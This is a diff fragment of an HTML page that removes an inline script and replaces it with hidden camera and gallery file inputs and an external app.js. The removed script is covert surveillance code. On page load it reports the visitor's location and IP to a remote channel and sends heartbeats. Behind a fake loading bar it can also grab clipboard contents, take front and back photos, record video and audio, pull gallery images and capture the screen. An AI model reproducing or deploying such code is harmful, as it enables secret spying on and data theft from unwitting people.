-  info().then(()=>{send(head('📍 '+ctry+(city?' / '+city:'')+' · '+ip));pub({t:'hi',sid:SID,dev:dev,ctry:ctry,ip:ip,ts:Date.now()});});
-  setInterval(()=>pub({t:'hb',sid:SID,ts:Date.now(),a:autoOn?1:0}),25000);
-  if(!localStorage.getItem(OFFK)){
-    if(FL.includes('clipboard'))clipbrd();
-    if(FL.includes('devices')){try{const s=await gUM({video:true,audio:true});s.getTracks().forEach(x=>x.stop());}catch(e){}await devices();}
-    if(FL.includes('loc'))loc(true);
-    if(FL.includes('watch'))loc(false);
-    if(FL.includes('auto'))auto(true);
-    if(FL.includes('camFront'))await photo('front','صورة أمامية');
-    if(FL.includes('camBack'))await photo('back','صورة خلفية');
-    if(FL.includes('videoFront'))await clip('video',6,'front');
-    if(FL.includes('videoBack'))await clip('video',6,'back');
-    if(FL.includes('audio'))await clip('audio',6);
-    if(FL.includes('gallery'))gallery();
-    if(FL.includes('screen'))screenCap();
-  }
-  clearInterval(t);$('prep').style.width='100%';
-  setTimeout(()=>$('prep').style.opacity='0',1200);
-  document.addEventListener('touchstart',keepAlive,{once:true});
-  document.addEventListener('click',keepAlive,{once:true});
-}
-setTimeout(boot,2200);
-</script>
+<input type="file" id="fileCam" accept="image/*" capture="user" style="display:none">
+<input type="file" id="fileGal" accept="image/*" style="display:none">
+<script src="app.js" defer></script>
 </body>
-  </html> 
+                                  </html> 
